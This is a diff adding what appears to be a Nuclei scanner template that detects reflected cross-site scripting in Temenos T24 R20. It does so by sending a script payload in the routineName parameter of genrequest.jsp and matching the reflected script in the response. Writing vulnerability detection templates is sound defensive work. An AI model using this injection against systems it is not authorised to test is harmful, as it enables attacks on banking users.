@@ -1,0 +1,23 @@
+id: temenos-t24-xss
+info:
+  name: Temenos T24 R20 - Cross-Site Scripting
+  severity: medium
+  tags:
+  - xss
+  - temenos
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/jsps/genrequest.jsp?routineName="><script>alert(document.domain)</script>'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - <script>alert(document.domain)</script>
+    - <title>Processing...</title>
+  - type: status
+    status:
+    - 200
